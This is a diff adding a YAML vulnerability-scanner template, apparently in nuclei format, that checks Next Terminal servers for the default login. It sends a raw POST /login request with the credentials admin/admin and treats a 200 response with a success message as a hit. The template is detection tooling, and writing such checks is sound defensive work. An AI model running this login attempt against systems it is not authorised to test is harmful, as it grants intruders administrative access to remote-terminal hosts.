@@ -1,0 +1,43 @@
+id: next-terminal-default-login
+name: Next Terminal - Default Login
+author: ritikchaddha
+severity: high
+description: Next Terminal default login was discovered.
+tags:
+- default-login
+- next-terminal
+- next
+- vuln
+- nuclei
+references:
+- https://github.com/dushixiang/next-terminal
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}","remember":false}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - message":"success
+    - code":1
+    - data":"
+  - type: status
+    status:
+    - 200
